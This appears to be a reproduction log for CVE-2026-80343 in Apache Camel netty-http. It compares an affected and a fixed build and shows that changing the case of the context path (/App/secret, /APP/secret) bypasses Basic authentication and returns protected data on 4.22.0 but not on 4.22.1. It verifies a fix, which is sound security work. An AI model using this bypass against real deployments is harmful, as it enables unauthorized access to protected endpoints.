@@ -1,0 +1,126 @@
+CVE-2026-80343 reproduction transcript
+generated: 2026-12-09T09:00:34Z  host: Linux 6.19.14+kali-amd64
+
+== images ==
+yixuan/camel-netty-http:4.22.0
+  id=sha256:46eec8becf469806cb02eb9634a80227469852de3f47109c4e03f59bb1832a42  created=2026-12-09T03:55:14.749724764-05:00  size=330692662
+  camel-netty-http inside /app.jar:
+    camel-netty-http-4.22.0.jar
+yixuan/camel-netty-http:4.22.1
+  id=sha256:3fa0e7a6bf23c591a88648cda604c435e153dd62d3cbc1a6ca1cb87ac8f07648  created=2026-12-09T03:55:15.995552286-05:00  size=330704310
+  camel-netty-http inside /app.jar:
+    camel-netty-http-4.22.1.jar
+
+== sources (upstream reproducer) ==
+repo: https://github.com/oscerd/CVE-2026-80343
+variant: camel-spring-boot (Camel Quarkus variant not built)
+note: cloned over the GitHub contents API; direct git clone was reset by peer
+
+== sources differ from upstream only in ==
+- pom.xml: camel.version stays a property so the same source builds 4.22.0 and 4.22.1
+- Dockerfile: also EXPOSE 8081 and take the jar as a build arg, so the
+  attacker's requests can come from the host instead of from inside the
+  container (upstream drives the attack from /exploit/attack on loopback)
+
+== the fix (upstream commits) ==
+main   9c18465443a0df60179e6abf96f7794983cd0637  -> 4.23.0
+4.22.x ccd49cc5049113c8be976ecef3d581da112b9918  -> 4.22.1
+4.18.x 1d280e815f350bbeb8888150cfb5a3d8eca3c7b9  -> 4.18.5
+
+== run: affected ==
+container id: 7787b57d1e6df9d9326ce03533af4d02580e882d78412767ea55617634a1fd37
+host port:    32830
+image:        sha256:46eec8becf469806cb02eb9634a80227469852de3f47109c4e03f59bb1832a42
+
+-- poc.log --
+kind      check                                                      observed                                       holds?
+------------------------------------------------------------------------------------------------------------------------------------
+control   /app/secret without credentials is rejected                HTTP 401, challenge=True, marker_in_body=False YES
+control   and the rejection is a Basic challenge, not a 404          WWW-Authenticate='Basic realm="cve-2026-80343" YES
+exploit   /App/secret (context-path case altered) reaches the route  HTTP 200, body='PROTECTED-ADMIN-DATA: reached  YES
+exploit   /APP/secret also bypasses                                  HTTP 200, marker=True                          YES
+exploit   /aPp/secret also bypasses                                  HTTP 200, marker=True                          YES
+exploit   /App/SECRET also bypasses                                  HTTP 200, marker=True                          YES
+evidence  the body is the protected route's own constant             'PROTECTED-ADMIN-DATA: reached the protected e YES
+
+REPRO_VERDICT: PASS no-credential GET /App/secret returned 200 with 'PROTECTED-ADMIN-DATA'; the same request in configured case returned 401.
+               security constraint skipped, protected route reached.
+
+-- capture.log --
+[pcap] 已停止。文件: /tmp/pcap-cve80343-affected/capture.pcap (9452 字节)
+[pcap] 包数: 70
+--- HTTP 事务摘要 ---
+      2 GET	/app/__capture_warmup__
+      1 GET	/APP/secret
+      1 GET	/App/SECRET
+      1 GET	/App/secret
+      1 GET	/aPp/secret
+      1 GET	/app/secret
+
+-- container.log (tail) --
+2026-12-09T09:00:19.102Z  INFO 1 --- [           main] com.example.Application                  : Starting Application v0.0.1-SNAPSHOT using Java 17.0.21.1 with PID 1 (/app.jar started by root in /)
+2026-12-09T09:00:19.112Z  INFO 1 --- [           main] com.example.Application                  : No active profile set, falling back to 1 default profile: "default"
+2026-12-09T09:00:24.013Z  INFO 1 --- [           main] com.example.Application                  : Started Application in 5.557 seconds (process running for 6.305)
+
+-- pcap affected --
+   Number of packets:   70
+   Capture duration:    2.755542899 seconds
+   Average packet rate: 25 packets/s
+                        Number of packets = 70
+   /app/__capture_warmup__	
+   /app/__capture_warmup__	
+   /app/secret	
+   /App/secret	
+   /APP/secret	
+   /aPp/secret	
+   /App/SECRET	
+a477e1407cc073491e922c1a228410ab227b2d2faf8a04ce796c8e8e5323057d  /home/kali/ai/cve-2026-80343/evidence/CVE-2026-80343-affected.pcap
+
+== run: fixed ==
+container id: 6dc35df5c992b2489933a11fe803c6f296863ad7415d1b0cffcc0e4fc32464f2
+host port:    32828
+image:        sha256:3fa0e7a6bf23c591a88648cda604c435e153dd62d3cbc1a6ca1cb87ac8f07648
+
+-- poc.log --
+kind      check                                                      observed                                       holds?
+------------------------------------------------------------------------------------------------------------------------------------
+control   /app/secret without credentials is rejected                HTTP 401, challenge=True, marker_in_body=False YES
+control   and the rejection is a Basic challenge, not a 404          WWW-Authenticate='Basic realm="cve-2026-80343" YES
+exploit   /App/secret (context-path case altered) reaches the route  HTTP 401, body=''                              no
+exploit   /APP/secret also bypasses                                  HTTP 401, marker=False                         no
+exploit   /aPp/secret also bypasses                                  HTTP 401, marker=False                         no
+exploit   /App/SECRET also bypasses                                  HTTP 401, marker=False                         no
+evidence  the body is the protected route's own constant             ''                                             no
+
+REPRO_VERDICT: PAPER-FIX-CONFIRMED on the fixed build, /App/secret returns 401 like /app/secret; no case variant leaked.
+
+-- capture.log --
+[pcap] 已停止。文件: /tmp/pcap-cve80343-fixed/capture.pcap (9260 字节)
+[pcap] 包数: 70
+--- HTTP 事务摘要 ---
+      2 GET	/app/__capture_warmup__
+      1 GET	/APP/secret
+      1 GET	/App/SECRET
+      1 GET	/App/secret
+      1 GET	/aPp/secret
+      1 GET	/app/secret
+
+-- container.log (tail) --
+2026-12-09T08:59:17.862Z  INFO 1 --- [           main] com.example.Application                  : Starting Application v0.0.1-SNAPSHOT using Java 17.0.21.1 with PID 1 (/app.jar started by root in /)
+2026-12-09T08:59:17.866Z  INFO 1 --- [           main] com.example.Application                  : No active profile set, falling back to 1 default profile: "default"
+2026-12-09T08:59:20.809Z  INFO 1 --- [           main] com.example.Application                  : Started Application in 3.43 seconds (process running for 3.963)
+
+-- pcap fixed --
+   Number of packets:   70
+   Capture duration:    2.279618474 seconds
+   Average packet rate: 30 packets/s
+                        Number of packets = 70
+   /app/__capture_warmup__	
+   /app/__capture_warmup__	
+   /app/secret	
+   /App/secret	
+   /APP/secret	
+   /aPp/secret	
+   /App/SECRET	
+4c671dec13ecb3574b7bca131cd650d1c931282f67d5f640914f76b62673534e  /home/kali/ai/cve-2026-80343/evidence/CVE-2026-80343-fixed.pcap
+
